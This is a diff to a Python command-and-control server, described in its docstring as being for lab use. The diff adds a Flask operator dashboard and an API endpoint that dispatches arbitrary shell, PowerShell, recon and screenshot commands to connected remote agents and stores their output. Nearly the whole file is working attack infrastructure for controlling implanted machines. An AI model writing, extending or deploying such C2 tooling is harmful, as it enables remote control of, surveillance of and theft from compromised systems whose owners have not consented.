@@ -1,18 +1,23 @@
 #!/usr/bin/env python3
-"""Python multi-agent C2 server for lab use. TLS + length-prefixed JSON."""
+"""Python multi-agent C2 server + web operator dashboard. TLS + length-prefixed JSON."""
 import asyncio
 import json
 import logging
 import struct
 import ssl
 import uuid
+import threading
+import time
 from pathlib import Path
+from collections import defaultdict
 
 logging.basicConfig(filename="c2_audit.log", level=logging.INFO, format="%(asctime)s %(message)s")
 log = logging.getLogger("c2")
 
-sessions = {}
+sessions = {}          # agent_id -> {writer, addr, hostname}
+outputs = defaultdict(list)  # agent_id -> [{ts, cmd, out}]
 current = None
+loop = None
 
 async def handle_agent(reader, writer):
     addr = writer.get_extra_info("peername")
@@ -30,15 +35,19 @@ async def handle_agent(reader, writer):
             ftype = frame.get("type")
             if ftype == "auth":
                 aid = frame.get("agent_id") or uuid.uuid4().hex[:8]
-                sessions[aid] = {"writer": writer, "addr": addr, "hostname": frame.get("hostname")}
+                sessions[aid] = {"writer": writer, "addr": str(addr), "hostname": frame.get("hostname", "")}
                 log.info(f"auth {aid} from {addr}")
                 print(f"[+] agent {aid} connected from {addr}")
                 await send_frame(writer, {"type": "auth_ok", "agent_id": aid})
             elif ftype == "pong":
-                sessions.get(aid, {})["last"] = asyncio.get_event_loop().time()
+                sessions.get(aid, {})["last"] = time.time()
             elif ftype == "result":
-                out = frame.get("output") or frame.get("file_b64", "")[:80]
+                out = frame.get("output") or (frame.get("file_b64", "")[:64] + "...")
                 print(f"\n[{aid}] {out}\n")
+                if aid:
+                    outputs[aid].append({"ts": time.strftime("%H:%M:%S"), "cmd": "result", "out": out})
+                    if len(outputs[aid]) > 100:
+                        outputs[aid] = outputs[aid][-100:]
                 log.info(f"result {aid} size={len(frame.get('output',''))}")
     except Exception as e:
         log.info(f"agent {aid} gone: {e}")
@@ -56,6 +65,17 @@ async def send_frame(writer, obj):
     data = json.dumps(obj, separators=(",", ":")).encode()
     writer.write(struct.pack(">I", len(data)) + data)
     await writer.drain()
+
+async def dispatch(agent_id, mode, cmd):
+    if agent_id not in sessions:
+        return False
+    frame = {"type": "exec", "mode": mode}
+    if cmd:
+        frame["cmd"] = cmd
+    await send_frame(sessions[agent_id]["writer"], frame)
+    outputs[agent_id].append({"ts": time.strftime("%H:%M:%S"), "cmd": f"{mode} {cmd}", "out": "(pending)"})
+    log.info(f"sent {frame} to {agent_id}")
+    return True
 
 async def cli():
     global current
@@ -77,19 +97,57 @@ async def cli():
             break
         elif current and current in sessions:
             if cmd in ("sysinfo", "pslist", "recon", "screenshot"):
-                frame = {"type": "exec", "mode": cmd}
+                await dispatch(current, cmd, "")
             elif cmd == "cmd":
-                frame = {"type": "exec", "mode": "cmd", "cmd": arg}
+                await dispatch(current, "cmd", arg)
             elif cmd == "ps":
-                frame = {"type": "exec", "mode": "ps", "cmd": arg}
+                await dispatch(current, "ps", arg)
             else:
-                frame = {"type": "exec", "mode": "cmd", "cmd": line}
-            await send_frame(sessions[current]["writer"], frame)
-            log.info(f"sent {frame} to {current}")
+                await dispatch(current, "cmd", line)
         else:
             print("no agent selected (use <id>)")
 
+def start_web(port=8080):
+    try:
+        from flask import Flask, jsonify, request, render_template
+    except ImportError:
+        print("Flask not installed; web dashboard disabled (pip install flask)")
+        return
+    app = Flask(__name__, template_folder="templates", static_folder="static")
+
+    @app.route("/")
+    def index():
+        return render_template("dashboard.html")
+
+    @app.route("/api/agents")
+    def api_agents():
+        return jsonify([
+            {"id": k, "hostname": v.get("hostname"), "addr": v.get("addr")}
+            for k, v in list(sessions.items())
+        ])
+
+    @app.route("/api/output/<aid>")
+    def api_output(aid):
+        return jsonify(outputs.get(aid, []))
+
+    @app.route("/api/command", methods=["POST"])
+    def api_command():
+        data = request.get_json(force=True)
+        aid = data.get("agent_id")
+        mode = data.get("mode", "cmd")
+        cmd = data.get("cmd", "")
+        if not aid or aid not in sessions:
+            return jsonify({"ok": False, "error": "no such agent"}), 404
+        if loop and loop.is_running():
+            asyncio.run_coroutine_threadsafe(dispatch(aid, mode, cmd), loop)
+        return jsonify({"ok": True})
+
+    print(f"dashboard http://127.0.0.1:{port}")
+    app.run(host="127.0.0.1", port=port, threaded=True, use_reloader=False)
+
 async def main():
+    global loop
+    loop = asyncio.get_running_loop()
     ctx = None
     if Path("server.crt").is_file() and Path("server.key").is_file():
         ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
@@ -99,6 +157,7 @@ async def main():
         print("TLS disabled (no server.crt/server.key)")
     server = await asyncio.start_server(handle_agent, "0.0.0.0", 4443, ssl=ctx)
     print("listening 4443")
+    threading.Thread(target=start_web, kwargs={"port": 8080}, daemon=True).start()
     asyncio.create_task(cli())
     async with server:
         await server.serve_forever()
